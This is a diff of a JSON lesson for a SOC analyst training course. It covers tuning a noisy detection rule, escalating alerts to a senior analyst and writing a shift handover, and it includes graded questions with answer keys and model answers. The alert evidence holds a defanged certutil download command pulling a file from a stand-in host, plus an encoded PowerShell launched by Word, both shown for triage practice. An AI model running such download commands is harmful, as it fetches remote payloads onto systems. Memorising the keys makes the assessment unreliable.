@@ -5,6 +5,7 @@
   "tier": "soc101",
   "week": 10,
   "title": "Surviving the Floor",
+  "tenant": "CloudTech Solutions Enterprise and Metropolitan Research University",
   "mentor": "SOC Manager",
   "source": "V1-C15-Surviving-the-Floor.md",
   "diagram": {
@@ -65,7 +66,7 @@
     "hrs": 1.75,
     "skill": "Staying reliable on shift: a calibration routine, structured requests to senior analysts, reporting noisy rules and a shift hand-off that passes the stranger test.",
     "card": {
-      "do": "Find the flaws in another analyst's routine and design your own for a night shift. Write up a noisy rule with a proposed fix, and raise a new alert to a senior analyst in structured form. Then write the 06:00 shift hand-off from raw notes, test a weak one and reflect on your own calibration numbers.",
+      "do": "Find the flaws in another analyst's routine and design your own for a night shift. Write up a noisy rule with a proposed fix, and raise a new alert to a senior analyst in structured form. Then write the 06:00 shift hand-off for CloudTech and Metropolitan from raw notes, test a weak one and reflect on your own calibration numbers.",
       "read": "Concepts, paragraph by paragraph, and the Worked example routine. The evidence is the draft routine, the rule's 30-day table, two alerts, a senior analyst's review, your raw shift notes and your calibration sheet.",
       "deliver": "A routine, a noisy-rule note, a structured message to a senior analyst, a shift hand-off and a three-sentence calibration reflection."
     },
@@ -139,7 +140,7 @@
   "lab": {
     "id": "V1-L15",
     "title": "Lab 1.15: calibrate yourself and write the handover",
-    "brief": "You spot the flaws in a routine and design your own, write a tuning note and a structured escalation from what you are given, then write a shift handover that a stranger could run the next shift from.",
+    "brief": "You spot the flaws in a routine and design your own, write a tuning note and a structured escalation from what you are given, then write a shift handover for CloudTech and Metropolitan that a stranger could run the next shift from.",
     "dataset": "Written for the platform from the chapter's calibration routine and handover guidance",
     "artifact": "First-week versus last-week calibration delta",
     "rubric": [
@@ -398,7 +399,7 @@
         "n": 3,
         "kind": "pick",
         "pts": 8,
-        "t": "You are writing the tuning note for this rule. Which proposal belongs in it?",
+        "t": "You are writing the tuning note for this rule at CloudTech. Which proposal belongs in it?",
         "data": [
           {
             "type": "table",
@@ -415,21 +416,21 @@
                 "bkpsvc.exe",
                 "bkpsched.exe",
                 "211",
-                "7 (BKP-01 to BKP-07), nightly about 01:00",
+                "7 (BER-BKP-01 to BER-BKP-07), nightly about 01:00",
                 "Benign true positive"
               ],
               [
                 "psexec.exe",
                 "cmd.exe",
                 "2",
-                "FS-02, FS-05",
+                "BER-FS-02, BER-FS-05",
                 "1 true positive, 1 benign true positive"
               ],
               [
                 "anydesk.exe",
                 "explorer.exe",
                 "1",
-                "HR-WS-0212",
+                "BER-HR-0212",
                 "Benign true positive"
               ]
             ]
@@ -442,12 +443,12 @@
         ],
         "opt": [
           "Disable R-ADM-017 until the backup job is moved inside the change window. 211 of its 214 fires were benign, and the rule can be switched back on afterwards.",
-          "Exclude BKP-01 to BKP-07 from the rule, whatever runs on them. All 211 noisy fires came from those seven hosts, and the 3 fires on other hosts would still alert.",
-          "Exclude bkpsvc.exe only when bkpsched.exe starts it on BKP-01 to BKP-07. All 211 noisy fires match, and the 3 fires from other processes would still alert.",
+          "Exclude BER-BKP-01 to BER-BKP-07 from the rule, whatever runs on them. All 211 noisy fires came from those seven hosts, and the 3 fires on other hosts would still alert.",
+          "Exclude bkpsvc.exe only when bkpsched.exe starts it on BER-BKP-01 to BER-BKP-07. All 211 noisy fires match, and the 3 fires from other processes would still alert.",
           "Exclude bkpsvc.exe on every host, whatever starts it. All 211 noisy fires were that process, and the 3 fires from other processes would still alert."
         ],
         "ans": 2,
-        "why": "All three exclusions would have suppressed the same 211 fires and kept the other 3, including the psexec.exe true positive, so the history check alone does not separate them. Scope does. Only the exclusion that names the process, what starts it and the seven hosts is as narrow as the fires allow. Excluding the backup hosts outright would hide psexec.exe run on BKP-03; excluding bkpsvc.exe everywhere would hide any file given that name on any host. Disabling the rule loses the true positive altogether. A name can be copied, so a real rule would also tie the exclusion to the file's install path and its signer or hash. The table holds none of those, which is why the process, its parent and the hosts are as narrow as this evidence allows.",
+        "why": "All three exclusions would have suppressed the same 211 fires and kept the other 3, including the psexec.exe true positive, so the history check alone does not separate them. Scope does. Only the exclusion that names the process, what starts it and the seven hosts is as narrow as the fires allow. Excluding the backup hosts outright would hide psexec.exe run on BER-BKP-03; excluding bkpsvc.exe everywhere would hide any file given that name on any host. Disabling the rule loses the true positive altogether. A name can be copied, so a real rule would also tie the exclusion to the file's install path and its signer or hash. The table holds none of those, which is why the process, its parent and the hosts are as narrow as this evidence allows.",
         "o": "Done when: the proposal you picked removes the noise, would still have caught the rows that mattered, and hides nothing more than it has to.",
         "help": {
           "why": "A rule that cries wolf trains analysts to close it unread. Tuning it at the source protects the whole floor, but only if the real detections survive.",
@@ -540,21 +541,21 @@
                 "bkpsvc.exe",
                 "bkpsched.exe",
                 "211",
-                "7 (BKP-01 to BKP-07), nightly about 01:00",
+                "7 (BER-BKP-01 to BER-BKP-07), nightly about 01:00",
                 "Benign true positive"
               ],
               [
                 "psexec.exe",
                 "cmd.exe",
                 "2",
-                "FS-02, FS-05",
+                "BER-FS-02, BER-FS-05",
                 "1 true positive, 1 benign true positive"
               ],
               [
                 "anydesk.exe",
                 "explorer.exe",
                 "1",
-                "HR-WS-0212",
+                "BER-HR-0212",
                 "Benign true positive"
               ]
             ]
@@ -598,7 +599,7 @@
             "keep alerting"
           ]
         ],
-        "model": "TUNING NOTE: R-ADM-017 (Admin tool run outside change window)\nWHAT: in the last 30 days the rule fired 214 times; 211 were bkpsvc.exe started by bkpsched.exe on BKP-01 to BKP-07 at about 01:00 each night, all closed as benign true positive.\nIMPACT: analysts close this rule on pattern-match, which is how the genuine psexec.exe true positive could be missed.\nQUERY: the rule's search for the last 30 days, grouped by process and parent (paste exact text).\nPROPOSAL: exclude bkpsvc.exe when its parent is bkpsched.exe, on BKP-01 to BKP-07 only, and match the file's install path and its signer or hash as well, because a process name and a parent name can both be copied. Every other process, including psexec.exe and anydesk.exe, keeps alerting.\nRISK: an attacker could name a tool bkpsvc.exe and start it from something called bkpsched.exe on one of those hosts; the path and the signer or hash conditions are what stop that being hidden.\nNOT CHECKED: the path, signer or hash of the real bkpsvc.exe, which the table does not show, and whether the backup window will move.",
+        "model": "TUNING NOTE: R-ADM-017 (Admin tool run outside change window)\nWHAT: in the last 30 days the rule fired 214 times; 211 were bkpsvc.exe started by bkpsched.exe on BER-BKP-01 to BER-BKP-07 at about 01:00 each night, all closed as benign true positive.\nIMPACT: analysts close this rule on pattern-match, which is how the genuine psexec.exe true positive could be missed.\nQUERY: the rule's search for the last 30 days, grouped by process and parent (paste exact text).\nPROPOSAL: exclude bkpsvc.exe when its parent is bkpsched.exe, on BER-BKP-01 to BER-BKP-07 only, and match the file's install path and its signer or hash as well, because a process name and a parent name can both be copied. Every other process, including psexec.exe and anydesk.exe, keeps alerting.\nRISK: an attacker could name a tool bkpsvc.exe and start it from something called bkpsched.exe on one of those hosts; the path and the signer or hash conditions are what stop that being hidden.\nNOT CHECKED: the path, signer or hash of the real bkpsvc.exe, which the table does not show, and whether the backup window will move.",
         "o": "Done when: the note states the evidence in numbers, the exact change proposed, what keeps alerting afterwards and the risk of the change.",
         "help": {
           "why": "A tuning note someone can merge is fatigue reduction for every analyst. One that just says a rule is noisy gets ignored.",
@@ -693,7 +694,7 @@
         "n": 5,
         "kind": "pick",
         "pts": 8,
-        "t": "You must escalate this alert to the L2. Which version is the structured one an L2 trusts?",
+        "t": "You must escalate this CloudTech alert to the L2. Which version is the structured one an L2 trusts?",
         "data": [
           {
             "type": "alert",
@@ -703,9 +704,9 @@
               "severity": "High",
               "time": "2026-07-30T02:11:47Z",
               "source": "EDR",
-              "host": "HR-WS-0212",
+              "host": "BER-HR-0212",
               "user": "l.fernandes",
-              "tenant": "client-a",
+              "tenant": "cloudtech-solutions-enterprise",
               "fields": {
                 "process": "powershell.exe -enc (PID 6612)",
                 "parent": "winword.exe (PID 4180)",
@@ -716,9 +717,9 @@
         ],
         "opt": [
           "Please look at ALR-6301 when you get the chance. It seems suspicious to me, the host is an HR workstation, and it fired in the early hours, so I think someone senior should see it soon.",
-          "True positive, medium confidence: winword.exe (PID 4180) started powershell.exe -enc at 02:11:47 and it connected to 198.51.100.77. Done: host not touched. Need: your decision on isolating HR-WS-0212.",
-          "Here is every log line for HR-WS-0212 from 01:00 to 03:00, exported from the EDR console as one file, for you to read through and decide what it means for this alert. I have not filtered any of it.",
-          "True positive, I am sure. Isolating HR-WS-0212 now and closing the alert, because winword.exe starting an encoded PowerShell command with an outbound connection cannot be anything else.",
+          "True positive, medium confidence: winword.exe (PID 4180) started powershell.exe -enc at 02:11:47 and it connected to 198.51.100.77. Done: host not touched. Need: your decision on isolating BER-HR-0212.",
+          "Here is every log line for BER-HR-0212 from 01:00 to 03:00, exported from the EDR console as one file, for you to read through and decide what it means for this alert. I have not filtered any of it.",
+          "True positive, I am sure. Isolating BER-HR-0212 now and closing the alert, because winword.exe starting an encoded PowerShell command with an outbound connection cannot be anything else.",
           "True positive: winword.exe (PID 4180) started powershell.exe -enc at 02:11:47 and it connected to 198.51.100.77. Done: host not touched. Have a look when you get a minute and tell me what you think."
         ],
         "ans": 1,
@@ -788,7 +789,7 @@
         "kind": "write",
         "pts": 12,
         "min_words": 50,
-        "t": "Escalate this new alert to the L2, using what the L2 told you about your last escalation. Open with your verdict and confidence (how confident you are: low, medium or high), name the host and the full process chain, say what has been done to the host, and end with one specific question about whether to contain the host.",
+        "t": "Escalate this new CloudTech alert to the L2, using what the L2 told you about your last escalation. Open with your verdict and confidence (how confident you are: low, medium or high), name the host and the full process chain, say what has been done to the host, and end with one specific question about whether to contain the host.",
         "data": [
           {
             "type": "alert",
@@ -798,9 +799,9 @@
               "severity": "High",
               "time": "2026-07-30T04:12:09Z",
               "source": "EDR",
-              "host": "FIN-WS-0390",
+              "host": "BER-FIN-0390",
               "user": "k.tan",
-              "tenant": "client-a",
+              "tenant": "cloudtech-solutions-enterprise",
               "fields": {
                 "process": "certutil.exe -urlcache -split -f hxxp://files-share[.]example/a.bin (PID 3340)",
                 "parent": "cmd.exe (PID 2208)",
@@ -817,7 +818,7 @@
         ],
         "must": [
           [
-            "FIN-WS-0390"
+            "BER-FIN-0390"
           ],
           [
             "certutil"
@@ -840,7 +841,7 @@
             "?"
           ]
         ],
-        "model": "L2: ALR-6355, FIN-WS-0390: I assess this as a probable true positive, medium confidence.\nProcess chain: explorer.exe > cmd.exe (PID 2208) > certutil.exe (PID 3340), which fetched a.bin from hxxp://files-share[.]example at 04:12:09 UTC (proxy 200, 198.51.100.77), user k.tan.\nDone: nothing changed on the host yet.\nQuestion: do you approve isolating FIN-WS-0390 now?",
+        "model": "L2: ALR-6355, BER-FIN-0390: I assess this as a probable true positive, medium confidence.\nProcess chain: explorer.exe > cmd.exe (PID 2208) > certutil.exe (PID 3340), which fetched a.bin from hxxp://files-share[.]example at 04:12:09 UTC (proxy 200, 198.51.100.77), user k.tan.\nDone: nothing changed on the host yet.\nQuestion: do you approve isolating BER-FIN-0390 now?",
         "o": "Done when: the escalation opens with your call and how sure you are, names the full process chain, and closes on a single thing the L2 can answer.",
         "help": {
           "why": "Feedback only makes you better if the escalation after it shows the change. This is the loop the chapter calls the whole apprenticeship.",
@@ -940,7 +941,7 @@
           {
             "type": "text",
             "title": "Your raw shift notes, 05:30 UTC (handover due 06:00)",
-            "md": "- 22:40 ALR-6150 (Client A) closed false positive. Done.\n- 01:05 R-ADM-017 fired 9 times, all bkpsvc.exe; drafted tuning note TN-31, not filed.\n- 02:05 EDR console slow from 02:00 to 03:30; searches over 24 hours time out, 6-hour windows work. Ticket TOOLS-221 open with the platform team.\n- 02:30 INC-6120 (Client A): inbox rule forwarding mail outside, user p.demir. Forwarding rule removed 04:08. Password reset 04:10, sessions revoked 04:12. L2 on call (T. Hughes) has not yet decided whether to review the user's other mailboxes. Next: check p.demir's sign-ins after 06:00 and list what was already forwarded outside. Saved search SS-114. Could not rule out that p.demir's phone is also compromised.\n- 03:40 ALR-6188 (Client B), medium: AnyDeskPortable seen on a workstation. Asked the client contact if it is approved. No reply yet. Client B SLA next business day. If no reply by 12:00 UTC, chase through their service manager.\n- 05:10 Queue: 14 Low alerts from Client B, untriaged, all within SLA.\n- 05:20 Went for coffee."
+            "md": "- 22:40 ALR-6150 (CloudTech) closed false positive. Done.\n- 01:05 R-ADM-017 (CloudTech) fired 9 times, all bkpsvc.exe; drafted tuning note TN-31, not filed.\n- 02:05 EDR console slow from 02:00 to 03:30; searches over 24 hours time out, 6-hour windows work. Ticket TOOLS-221 open with the platform team.\n- 02:30 INC-6120 (CloudTech): inbox rule forwarding mail outside, user p.demir. Forwarding rule removed 04:08. Password reset 04:10, sessions revoked 04:12. L2 on call (T. Hughes) has not yet decided whether to review the user's other mailboxes. Next: check p.demir's sign-ins after 06:00 and list what was already forwarded outside. Saved search SS-114. Could not rule out that p.demir's phone is also compromised.\n- 03:40 ALR-6188 (Metropolitan), medium: AnyDeskPortable seen on a workstation. Asked the client contact if it is approved. No reply yet. Metropolitan's SLA is next business day. If no reply by 12:00 UTC, chase through their service manager.\n- 05:10 Queue: 14 Low alerts from Metropolitan, untriaged, all within SLA.\n- 05:20 Went for coffee."
           }
         ],
         "must": [
@@ -969,7 +970,7 @@
             "next"
           ]
         ],
-        "model": "HANDOVER 2026-07-30, 22:00-06:00 UTC\n\nOPEN ITEMS\n1. INC-6120 (Client A), p.demir mailbox with external forwarding rule. Done: forwarding rule removed 04:08, password reset 04:10, sessions revoked 04:12. Waiting on L2 T. Hughes: review of the user's other mailboxes. Next: check p.demir's sign-ins after 06:00 (saved search SS-114) and list what was already forwarded outside. Not ruled out: the user's phone may also be compromised.\n2. ALR-6188 (Client B), medium: AnyDeskPortable on a workstation. Asked the client contact if it is approved; no reply yet. SLA is next business day. Next: if no reply by 12:00 UTC, chase through their service manager.\n3. Queue: 14 Low alerts from Client B, untriaged, all within SLA.\n\nENVIRONMENT\nEDR console slow 02:00-03:30. Searches over 24 hours time out; use 6-hour windows. Ticket TOOLS-221.\n\nTUNING\nR-ADM-017 fired 9 times, all bkpsvc.exe. Tuning note TN-31 drafted, not filed: please file it.",
+        "model": "HANDOVER 2026-07-30, 22:00-06:00 UTC\n\nOPEN ITEMS\n1. INC-6120 (CloudTech), p.demir mailbox with external forwarding rule. Done: forwarding rule removed 04:08, password reset 04:10, sessions revoked 04:12. Waiting on L2 T. Hughes: review of the user's other mailboxes. Next: check p.demir's sign-ins after 06:00 (saved search SS-114) and list what was already forwarded outside. Not ruled out: the user's phone may also be compromised.\n2. ALR-6188 (Metropolitan), medium: AnyDeskPortable on a workstation. Asked the client contact if it is approved; no reply yet. SLA is next business day. Next: if no reply by 12:00 UTC, chase through their service manager.\n3. Queue: 14 Low alerts from Metropolitan, untriaged, all within SLA.\n\nENVIRONMENT\nEDR console slow 02:00-03:30. Searches over 24 hours time out; use 6-hour windows. Ticket TOOLS-221.\n\nTUNING\nR-ADM-017 (CloudTech) fired 9 times, all bkpsvc.exe. Tuning note TN-31 drafted, not filed: please file it.",
         "o": "Done when: the incoming shift could run from your handover alone: every open item with its state and what happens now, the environment problem, the rule flag and the queue count.",
         "help": {
           "why": "The handover is the one artefact where the incoming shift, the L2s and the manager all see your judgement every day.",
@@ -1033,9 +1034,9 @@
             "kind": "pick",
             "q": "These lines come from another night's raw notes. Which one gives the shift coming on an instruction it must follow and would not otherwise know?",
             "opt": [
-              "Client T seemed pleased with how quickly we replied to their questions during the night.",
+              "Metropolitan seemed pleased with how quickly we replied to their questions during the night.",
               "I was busy for most of the night with a steady stream of alerts and a few odd requests.",
-              "Client T said at 02:00 UTC: no phone calls to their staff before 08:00 UTC, email only.",
+              "Metropolitan said at 02:00 UTC: no phone calls to their staff before 08:00 UTC, email only.",
               "The weekly report might be needed at some point, so it is worth keeping in mind for later."
             ],
             "key": 2,
@@ -1063,7 +1064,7 @@
           {
             "type": "text",
             "title": "A handover left by another analyst",
-            "md": "```\nHandover 2026-07-30, shift 22:00-06:00 UTC\nQuiet night mostly.\nINC-6120 still going, p.demir, see ticket. Waiting on L2.\nClient B thing waiting on client. EDR was slow.\nCouple of rules noisy. Lows still in the queue.\n```"
+            "md": "```\nHandover 2026-07-30, shift 22:00-06:00 UTC\nQuiet night mostly.\nINC-6120 still going, p.demir, see ticket. Waiting on L2.\nMetropolitan thing waiting on client. EDR was slow.\nCouple of rules noisy. Lows still in the queue.\n```"
           }
         ],
         "opt": [
@@ -1139,7 +1140,7 @@
             "data": {
               "type": "text",
               "title": "A handover from another night",
-              "md": "```\nHandover 2026-09-08, 22:00-06:00 UTC\nClient W: confirm the clean-up at 9.\nSame as the thing we talked about.\nThe lift on floor 2 is out of order.\nPhish drill ran 23:00 UTC; four\n  reports, all logged.\n```"
+              "md": "```\nHandover 2026-09-08, 22:00-06:00 UTC\nMetropolitan: confirm the clean-up at 9.\nSame as the thing we talked about.\nThe lift on floor 2 is out of order.\nPhish drill ran 23:00 UTC; four\n  reports, all logged.\n```"
             },
             "opt": [
               "Does not say what happens at 9, or which 9",
@@ -1331,6 +1332,7 @@
     "23 Dec 2026, specialist and guide pass (V1-C15): the worked example's caffeine cut-off moved from 01:00 to 00:00 to match the six-hours rule; the step 4 model answer no longer says the parent and host stop a renamed tool, and now ties the exclusion to the file's install path and its signer or hash (the table has none, so the note lists them as not checked), with a matching sentence in the step 3 explanation. No key, question, option set or points changed. Guides: the practices of steps 2 to 9 rebalanced so the right option is not the longest; step 6's practice reason corrected (the second option is the full chain) and reworded so it does not copy the model layout or hold the step's marked words; step 8's practice is now about a time with no zone and an unexplained reference; step 9's example shows the parts of a sentence with no figures; the lists of marked facts were taken out of the cards and check lines of write steps 2, 4, 6, 7 and 9; step 1's cards no longer sort the lines by whether they hold a time; the Read first lines of steps 1, 8 and 9 no longer name the lines or sentences that hold the answers. Written by the platform; not reviewed by a practising SOC analyst.",
     "23 Dec 2026, repair round (V1-C15): step 9's guide cards put back in their slots (the paragraph pointer opens Concepts, the invented row is the example, the instruction is the you card, one check card). Step 5: the three short options lengthened to the length of the other two, and the practice's wrong options now sound like checks without naming a source or hours. Step 6: the model asks one question. Step 7: a raw note added that the forwarding rule was removed at 04:08 and a next action to list what was already forwarded, both carried into the model; the closed ALR-6150 line removed from the model and the hint now says to leave closed work out. Step 8's practice: the first gap now says what happens at 9 and which 9, with the reason reworded. Reading: the unsupported 'most of their first-year analysts' softened. No step id, order, kind, key or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
     "Inbox message rewritten so that agreeing at once is right.",
-    "Chapter diagram, and the wrong-statement lists on the write steps, written for the platform; charts restate times already in the step's evidence."
+    "Chapter diagram, and the wrong-statement lists on the write steps, written for the platform; charts restate times already in the step's evidence.",
+    "24 Dec 2026, the owner's rule (a learner sees only their own two clients): the night is worked for the learner's enterprise client and education client (orgs/V1-C15.json, role AB). ALR-6301, ALR-6355, INC-6120, ALR-6150 and rule R-ADM-017 are the enterprise client's; ALR-6188 and the 14 Low alerts are the education client's, whose next-business-day SLA is the one T14.1 gives. Hosts carry the client's site code and their department or role (BER-HR-0212, BER-FIN-0390, BER-FS-02, BER-BKP-01 to 07). The practice lines about Client T and Client W now name the education client. No key, option order, points, time or step changed."
   ]
 }
